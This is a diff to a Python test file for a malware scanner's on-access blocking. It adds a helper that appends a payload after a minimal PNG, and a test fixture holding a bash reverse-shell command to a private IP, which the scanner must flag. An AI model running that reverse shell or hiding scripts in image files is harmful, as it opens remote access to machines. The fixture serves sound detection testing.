@@ -2,9 +2,37 @@
 how it de-duplicates burst writes. The fanotify syscall layer itself needs root
 and is exercised manually; here we pin the filtering and dedup decisions."""
 
+import struct
+import zlib
 from pathlib import Path
 
+from aegisx_api.operator.scan import scan_bytes
 from aegisx_api.operator.scan_watch import _DEFAULT_MAX_BYTES, _Dedup, _default_roots, _should_scan
+
+
+def _png_with_trailing(payload: bytes) -> bytes:
+    def chunk(t: bytes, d: bytes) -> bytes:
+        return struct.pack(">I", len(d)) + t + d + struct.pack(">I", zlib.crc32(t + d) & 0xFFFFFFFF)
+
+    png = (
+        b"\x89PNG\r\n\x1a\n"
+        + chunk(b"IHDR", struct.pack(">IIBBBBB", 1, 1, 8, 2, 0, 0, 0))
+        + chunk(b"IDAT", zlib.compress(b"\x00\xff\xff\xff"))
+        + chunk(b"IEND", b"")
+    )
+    return png + payload
+
+
+def test_block_decision_flags_image_with_embedded_script() -> None:
+    # What --block scans via the fanotify fd: a PNG carrying a hidden reverse shell.
+    data = _png_with_trailing(b"\n#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.9/4444 0>&1\n")
+    report = scan_bytes(data, "cute-cat.png")
+    assert report.hits and report.score >= 60  # -> on-access blocking would DENY
+
+
+def test_block_decision_allows_a_clean_file() -> None:
+    report = scan_bytes(b"just my holiday notes\nnothing to see here\n", "notes.txt")
+    assert report.score < 60  # -> on-access blocking would ALLOW
 
 
 def _write(path: Path, data: bytes = b"x") -> str:
